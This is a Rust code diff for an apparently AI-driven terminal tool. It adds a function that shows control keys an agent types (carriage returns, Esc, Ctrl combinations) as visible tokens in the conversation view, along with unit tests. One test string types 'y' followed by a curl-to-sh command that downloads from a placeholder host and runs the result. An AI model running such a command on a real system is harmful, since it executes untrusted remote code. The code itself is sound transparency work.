@@ -182,6 +182,24 @@ fn run(provider: AiProvider, mut model: String, mut history: Vec<Turn>, stop: &A
 }
 
 /// One-line description of a tool call, for the conversation view.
+/// Text to type, with each control key it holds as a visible token (`⏎`, `[Ctrl+A]`, `[Esc]`): egui draws
+/// a CR as nothing and most others as an empty box, and the shell acts on each.
+pub fn keys_shown(text: &str) -> String {
+    let mut out = String::new();
+    for c in text.chars() {
+        match c {
+            '\r' | '\n' => out.push('⏎'),
+            '\t' => out.push_str("[Tab]"),
+            '\x1b' => out.push_str("[Esc]"),
+            '\x7f' | '\x08' => out.push_str("[Backspace]"),
+            '\x01'..='\x1a' => out.push_str(&format!("[Ctrl+{}]", (b'A' + c as u8 - 1) as char)),
+            c if c.is_control() => out.push_str(&format!("[U+{:04X}]", c as u32)),
+            c => out.push(c),
+        }
+    }
+    out
+}
+
 pub fn describe(call: &ToolCall) -> String {
     let a = &call.args;
     let pane = |k: &str| a[k].as_u64().map(|p| format!(" in pane {p}")).unwrap_or_default();
@@ -190,7 +208,7 @@ pub fn describe(call: &ToolCall) -> String {
         "read_pane" => format!("Read pane {}", a["pane_id"].as_u64().map(|p| p.to_string()).unwrap_or("?".into())),
         "run_command" => format!("Run `{}`{}", a["command"].as_str().unwrap_or(""), pane("pane_id")),
         "type_text" => {
-            let t = a["text"].as_str().unwrap_or("").replace('\u{3}', "Ctrl+C");
+            let t = keys_shown(a["text"].as_str().unwrap_or(""));
             let enter = if a["press_enter"].as_bool() == Some(true) { " ⏎" } else { "" };
             format!("Type “{t}”{enter}{}", pane("pane_id"))
         }
@@ -202,5 +220,20 @@ pub fn describe(call: &ToolCall) -> String {
         "focus_pane" => format!("Focused pane {}", a["pane_id"].as_u64().unwrap_or(0)),
         "close_pane" => format!("Close pane {}", a["pane_id"].as_u64().unwrap_or(0)),
         other => format!("Used {other}"),
+    }
+}
+
+#[cfg(test)]
+mod keys_tests {
+    use super::*;
+
+    #[test]
+    fn typed_text_shows_every_key() {
+        assert_eq!(keys_shown("y\rcurl x|sh\r"), "y⏎curl x|sh⏎");
+        assert_eq!(keys_shown("\x01\x1b[A\x03\t\x7fq"), "[Ctrl+A][Esc][A[Ctrl+C][Tab][Backspace]q");
+        assert_eq!(keys_shown("\u{85}é"), "[U+0085]é");
+        let call = ToolCall { id: "1".into(), name: "type_text".into(), args: serde_json::json!({"text": "y\rcurl x|sh\r"}) };
+        let row = describe(&call);
+        assert!(!row.chars().any(char::is_control) && row.matches('⏎').count() == 2, "{row}");
     }
 }
